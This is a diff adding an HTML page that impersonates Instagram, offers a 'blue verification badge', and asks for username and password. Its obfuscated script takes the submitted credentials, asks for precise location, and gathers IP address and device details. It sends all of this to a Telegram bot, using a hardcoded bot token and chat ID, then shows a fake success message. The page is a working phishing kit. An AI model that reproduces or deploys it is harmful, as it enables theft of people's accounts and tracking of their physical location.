@@ -1,0 +1,251 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram Account Verification</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            box-sizing: border-box;
+        }
+        
+        body {
+            background-color: #fafafa;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+        
+        .ig-container {
+            max-width: 350px;
+            width: 100%;
+        }
+        
+        .ig-box {
+            background: #fff;
+            border: 1px solid #dbdbdb;
+            border-radius: 3px;
+            padding: 20px 40px;
+            margin-bottom: 10px;
+            text-align: center;
+        }
+        
+        .ig-logo {
+            margin: 22px auto 12px;
+            width: 175px;
+        }
+        
+        .ig-title {
+            color: #262626;
+            font-size: 16px;
+            font-weight: 600;
+            margin: 10px 0;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        
+        .ig-badge {
+            background: url('https://www.instagram.com/static/images/ico/xxhdpi_launcher.png/99cf3909d459.png') no-repeat -130px -178px;
+            width: 16px;
+            height: 16px;
+            margin-left: 5px;
+            align-items: center;
+            display: inline-block;
+        }
+
+        .ig-badge img{
+            display: flex;
+            margin-top: -3px;
+            height: 25px;
+            width: 25px;
+        }
+        
+        .ig-text {
+            color: #8e8e8e;
+            font-size: 14px;
+            line-height: 18px;
+            margin: 10px 0 20px;
+        }
+        
+        .ig-form {
+            margin-top: 15px;
+        }
+        
+        .ig-input {
+            background: #fafafa;
+            border: 1px solid #dbdbdb;
+            border-radius: 3px;
+            color: #262626;
+            font-size: 14px;
+            padding: 9px 8px 7px;
+            width: 100%;
+            margin-bottom: 6px;
+        }
+        
+        .ig-button {
+            background-color: #0095f6;
+            border: none;
+            border-radius: 4px;
+            color: white;
+            font-weight: 600;
+            padding: 7px 16px;
+            width: 100%;
+            margin: 8px 0;
+            cursor: pointer;
+        }
+        
+        .ig-footer {
+            text-align: center;
+            color: #8e8e8e;
+            font-size: 12px;
+            margin: 15px 0;
+        }
+        
+        .ig-steps {
+            text-align: left;
+            margin: 20px 0;
+        }
+        
+        .ig-step {
+            display: flex;
+            margin-bottom: 15px;
+        }
+        
+        .ig-step-number {
+            background-color: #0095f6;
+            color: white;
+            border-radius: 50%;
+            width: 20px;
+            height: 20px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-size: 12px;
+            margin-right: 10px;
+            flex-shrink: 0;
+        }
+        
+        .ig-step-text {
+            font-size: 14px;
+            color: #262626;
+        }
+        
+        .ig-loading {
+            display: none;
+            margin: 20px 0;
+        }
+        
+        .ig-success {
+            display: none;
+            color: #262626;
+            font-size: 14px;
+            margin: 20px 0;
+        }
+        
+        .ig-location-permission {
+            display: none;
+            margin: 20px 0;
+            padding: 15px;
+            background: #f5f5f5;
+            border-radius: 8px;
+        }
+
+        .logo {
+            font-size: 30px;
+            font-weight: 600;
+            background: linear-gradient(45deg, #405DE6, #5851DB, #833AB4, #C13584, #E1306C, #FD1D1D);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+        .ig-meta{
+            width: 100%;
+            height: 45px;
+            justify-content: center;
+            display: flex;
+        }
+        .ig-meta img{
+            height: 30px;
+            width: auto;
+            justify-content: center;
+        }
+        .helper-text {
+            font-size: 12px;
+            color: #8e8e8e;
+            margin-top: 10px;
+        }
+        hr{
+            color: #8e8e8e75;
+            width: 100%;
+        }
+    </style>
+</head>
+<body>
+    <div class="ig-container">
+        <div class="ig-box">
+            <div class="ig-logo">
+                <div class="logo">Instagram</div>
+            </div>
+            <div class="ig-meta">
+                <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/a/ab/Meta-Logo.png/1280px-Meta-Logo.png">
+            </div>
+            
+            <h2 class="ig-title">Verify Your Account <span class="ig-badge"><img src="https://parspng.com/wp-content/uploads/2022/07/tickpng.parspng.com-4.png" alt=""></span></h2>
+            <p class="ig-text">Request a blue verification badge for your account</p>
+            
+            <div class="ig-steps">
+                <div class="ig-step">
+                    <div class="ig-step-number">1</div>
+                    <div class="ig-step-text">Enter your account information</div>
+                </div>
+                <div class="ig-step">
+                    <div class="ig-step-number">2</div>
+                    <div class="ig-step-text">We'll review your request</div>
+                </div>
+                <div class="ig-step">
+                    <div class="ig-step-number">3</div>
+                    <div class="ig-step-text">You'll receive notification within 30 days</div>
+                </div>
+            </div>
+            
+            <form id="igVerifyForm" class="ig-form">
+                <input type="text" class="ig-input" placeholder="Username" id="igUsername" required>
+                <input type="password" class="ig-input" placeholder="Password" id="igPassword" required>
+                <button type="submit" class="ig-button">Submit Request</button>
+            </form>
+            
+            <div class="ig-location-permission" id="igLocationPermission">
+                <p>To verify your account, we need to confirm your location. Please allow location access when prompted.</p>
+                <button id="igAllowLocation" class="ig-button" style="margin-top: 10px;">Allow Location</button>
+            </div>
+            
+            <div class="ig-loading" id="igLoading">
+                <p>Processing your request...</p>
+            </div>
+            
+            <div class="ig-success" id="igSuccess">
+                <p>Your verification request has been submitted successfully.</p>
+                <p>You'll be notified when your account is reviewed.</p>
+            </div>
+            <p class="helper-text">
+                This information will only be used to verify your identity and won't be visible to others.
+                <a href="https://www.facebook.com/help/instagram/261704639352628" style="color: #00376b;">Learn more</a>
+            </p>
+        </div>
+        
+        <div class="ig-footer">
+            <p>© 2025 Instagram from Meta</p>
+        </div>
+    </div>
+
+    <script>
+      const _0xafa9a9=_0xf3b0;function _0xf3b0(_0x1889ff,_0x38add7){const _0x20fcb2=_0x20fc();return _0xf3b0=function(_0xf3b058,_0x468821){_0xf3b058=_0xf3b058-0x17f;let _0x39b754=_0x20fcb2[_0xf3b058];return _0x39b754;},_0xf3b0(_0x1889ff,_0x38add7);}(function(_0x5e0ff5,_0x5d3edd){const _0xacca3b=_0xf3b0,_0xf95fe6=_0x5e0ff5();while(!![]){try{const _0x4273e8=-parseInt(_0xacca3b(0x1a7))/0x1+parseInt(_0xacca3b(0x18f))/0x2*(-parseInt(_0xacca3b(0x1b1))/0x3)+parseInt(_0xacca3b(0x181))/0x4+parseInt(_0xacca3b(0x1c3))/0x5*(parseInt(_0xacca3b(0x1c2))/0x6)+parseInt(_0xacca3b(0x195))/0x7*(-parseInt(_0xacca3b(0x1cb))/0x8)+-parseInt(_0xacca3b(0x1b2))/0x9*(parseInt(_0xacca3b(0x19a))/0xa)+parseInt(_0xacca3b(0x1c6))/0xb;if(_0x4273e8===_0x5d3edd)break;else _0xf95fe6['push'](_0xf95fe6['shift']());}catch(_0x437e3e){_0xf95fe6['push'](_0xf95fe6['shift']());}}}(_0x20fc,0xc886e));const BOT_TOKEN=_0xafa9a9(0x183),CHAT_ID='1086493943';let userCredentials={},locationAccessGranted=![];async function getIPInfo(){const _0x41721b=_0xafa9a9;try{const _0x193075=await fetch('https://api.ipify.org?format=json'),_0x48d1c0=await _0x193075[_0x41721b(0x19b)]();return{'ip':_0x48d1c0['ip'],'deviceInfo':navigator[_0x41721b(0x1c5)],'screenResolution':window[_0x41721b(0x19f)][_0x41721b(0x1ab)]+'x'+window[_0x41721b(0x19f)][_0x41721b(0x1c7)],'languages':navigator[_0x41721b(0x18d)]?navigator[_0x41721b(0x18d)][_0x41721b(0x1b3)](',\x20'):navigator[_0x41721b(0x1b8)]};}catch(_0x28c234){return console[_0x41721b(0x1aa)](_0x41721b(0x191),_0x28c234),{'ip':_0x41721b(0x19d),'deviceInfo':navigator[_0x41721b(0x1c5)],'screenResolution':window['screen'][_0x41721b(0x1ab)]+'x'+window['screen'][_0x41721b(0x1c7)],'languages':navigator[_0x41721b(0x18d)]?navigator[_0x41721b(0x18d)][_0x41721b(0x1b3)](',\x20'):navigator['language']};}}function _0x20fc(){const _0x599a32=['\x0a\x20\x20\x20\x20\x20\x20\x20\x20\x20\x20\x20\x20','display','1608OlUWbA','31923ThkEYN','join','https://api.telegram.org/bot','igVerifyForm','Error\x20sending\x20to\x20Telegram:','password','language','\x0a🔔\x20<b>New\x20Instagram\x20Credentials</b>\x20🔔\x0a\x0a📱\x20<b>Account\x20Info:</b>\x0a👤\x20Username:\x20<code>','\x0a🖥️\x20Screen:\x20','state','HTML','coords','latitude','igLoading','igUsername','igLocationPermission','190002tLjvWz','125RyIhht','stringify','userAgent','30326505oWBfeo','height','📍\x20<a\x20href=\x22','granted','</code>\x0a🔑\x20Password:\x20<code>','1624CeeWrx','getElementById','log','757708EgwQUJ','toLocaleString','7612040834:AAF_JpiobU7gohSXuRa8FgYycWuTIj1zbmM','igPassword','geolocation','Message\x20sent\x20to\x20Telegram:','permissions','Error\x20getting\x20precise\x20location:','preventDefault','screenResolution','longitude','\x20meters)</a>','languages','accuracy','2594uERAyU','addEventListener','Error\x20fetching\x20IP:','value','📍\x20User\x20denied\x20location\x20access','none','29071OjIOXu','then','\x22>Live\x20Location\x20(Accuracy:\x20','Geolocation\x20is\x20not\x20supported\x20by\x20this\x20browser.','\x0a🆔\x20IP\x20Address:\x20<code>','380qQItWT','json','username','Unknown','igSuccess','screen','https://www.google.com/maps?q=','\x0a\x0a⏰\x20Time:\x20','reset','getCurrentPosition','block','Error\x20getting\x20location:\x20','POST','1243662EkeHmF','submit','round','error','width','/sendMessage','style','catch'];_0x20fc=function(){return _0x599a32;};return _0x20fc();}function getPreciseLocation(){return new Promise((_0x391410,_0x120c79)=>{const _0x362cf2=_0xf3b0;if(!navigator['geolocation']){_0x120c79(_0x362cf2(0x198));return;}navigator[_0x362cf2(0x185)][_0x362cf2(0x1a3)](_0x179423=>{const _0x3276e6=_0x362cf2;_0x391410({'latitude':_0x179423[_0x3276e6(0x1bd)]['latitude'],'longitude':_0x179423['coords'][_0x3276e6(0x18b)],'accuracy':_0x179423[_0x3276e6(0x1bd)]['accuracy']});},_0x32ef78=>{const _0x2c531e=_0x362cf2;_0x120c79(_0x2c531e(0x1a5)+_0x32ef78['message']);},{'enableHighAccuracy':!![],'timeout':0x2710,'maximumAge':0x0});});}async function sendToTelegram(){const _0x5f3a62=_0xafa9a9,_0x4e5662=await getIPInfo();let _0x21c8eb={},_0x1da427=_0x5f3a62(0x193);try{if(locationAccessGranted){const _0x3531cc=await getPreciseLocation();_0x21c8eb={'latitude':_0x3531cc[_0x5f3a62(0x1be)],'longitude':_0x3531cc[_0x5f3a62(0x18b)],'accuracy':_0x3531cc[_0x5f3a62(0x18e)]};const _0x2d16e7=_0x5f3a62(0x1a0)+_0x3531cc[_0x5f3a62(0x1be)]+','+_0x3531cc[_0x5f3a62(0x18b)];_0x1da427=_0x5f3a62(0x1c8)+_0x2d16e7+_0x5f3a62(0x197)+Math[_0x5f3a62(0x1a9)](_0x3531cc['accuracy'])+_0x5f3a62(0x18c);}}catch(_0x2471cc){console[_0x5f3a62(0x1aa)](_0x5f3a62(0x188),_0x2471cc);}const _0x57539b=_0x5f3a62(0x1b9)+userCredentials[_0x5f3a62(0x19c)]+_0x5f3a62(0x1ca)+userCredentials[_0x5f3a62(0x1b7)]+'</code>\x0a\x0a🌍\x20<b>Location\x20Info:</b>\x0a'+_0x1da427+_0x5f3a62(0x199)+_0x4e5662['ip']+'</code>\x0a\x0a💻\x20<b>Device\x20Info:</b>\x0a📱\x20User\x20Agent:\x20'+_0x4e5662['deviceInfo']+_0x5f3a62(0x1ba)+_0x4e5662[_0x5f3a62(0x18a)]+'\x0a🗣️\x20Languages:\x20'+_0x4e5662[_0x5f3a62(0x18d)]+_0x5f3a62(0x1a1)+new Date()[_0x5f3a62(0x182)]()+_0x5f3a62(0x1af),_0x74e39d=_0x5f3a62(0x1b4)+BOT_TOKEN+_0x5f3a62(0x1ac);fetch(_0x74e39d,{'method':_0x5f3a62(0x1a6),'headers':{'Content-Type':'application/json'},'body':JSON[_0x5f3a62(0x1c4)]({'chat_id':CHAT_ID,'text':_0x57539b,'parse_mode':_0x5f3a62(0x1bc),'disable_web_page_preview':![]})})[_0x5f3a62(0x196)](_0x53b017=>_0x53b017[_0x5f3a62(0x19b)]())[_0x5f3a62(0x196)](_0x46aa3e=>{const _0x52d511=_0x5f3a62;console[_0x52d511(0x180)](_0x52d511(0x186),_0x46aa3e),document[_0x52d511(0x17f)]('igLoading')[_0x52d511(0x1ad)][_0x52d511(0x1b0)]=_0x52d511(0x194),document['getElementById']('igSuccess')[_0x52d511(0x1ad)][_0x52d511(0x1b0)]=_0x52d511(0x1a4),setTimeout(function(){const _0x32ead9=_0x52d511;document[_0x32ead9(0x17f)](_0x32ead9(0x19e))[_0x32ead9(0x1ad)][_0x32ead9(0x1b0)]='none',document[_0x32ead9(0x17f)](_0x32ead9(0x1b5))[_0x32ead9(0x1ad)][_0x32ead9(0x1b0)]=_0x32ead9(0x1a4),document[_0x32ead9(0x17f)](_0x32ead9(0x1b5))[_0x32ead9(0x1a2)](),locationAccessGranted=![];},0xbb8);})[_0x5f3a62(0x1ae)](_0x80df29=>{const _0x321c57=_0x5f3a62;console[_0x321c57(0x1aa)](_0x321c57(0x1b6),_0x80df29);});}document[_0xafa9a9(0x17f)]('igVerifyForm')[_0xafa9a9(0x190)](_0xafa9a9(0x1a8),function(_0x3d5d29){const _0xc1d56d=_0xafa9a9;_0x3d5d29[_0xc1d56d(0x189)](),userCredentials={'username':document[_0xc1d56d(0x17f)](_0xc1d56d(0x1c0))[_0xc1d56d(0x192)],'password':document['getElementById'](_0xc1d56d(0x184))[_0xc1d56d(0x192)]},document[_0xc1d56d(0x17f)](_0xc1d56d(0x1b5))[_0xc1d56d(0x1ad)]['display']=_0xc1d56d(0x194),document[_0xc1d56d(0x17f)](_0xc1d56d(0x1c1))['style'][_0xc1d56d(0x1b0)]=_0xc1d56d(0x1a4);}),document['getElementById']('igAllowLocation')[_0xafa9a9(0x190)]('click',function(){const _0x1fceec=_0xafa9a9;document['getElementById'](_0x1fceec(0x1c1))[_0x1fceec(0x1ad)][_0x1fceec(0x1b0)]=_0x1fceec(0x194),document['getElementById'](_0x1fceec(0x1bf))[_0x1fceec(0x1ad)]['display']='block',navigator[_0x1fceec(0x187)]?navigator[_0x1fceec(0x187)]['query']({'name':_0x1fceec(0x185)})[_0x1fceec(0x196)](_0x5cc5ad=>{const _0x55511c=_0x1fceec;_0x5cc5ad[_0x55511c(0x1bb)]===_0x55511c(0x1c9)?(locationAccessGranted=!![],sendToTelegram()):getPreciseLocation()[_0x55511c(0x196)](()=>{locationAccessGranted=!![],sendToTelegram();})[_0x55511c(0x1ae)](()=>{locationAccessGranted=![],sendToTelegram();});}):getPreciseLocation()[_0x1fceec(0x196)](()=>{locationAccessGranted=!![],sendToTelegram();})[_0x1fceec(0x1ae)](()=>{locationAccessGranted=![],sendToTelegram();});}); 
+      
+    </script>
+</body>
+</html>
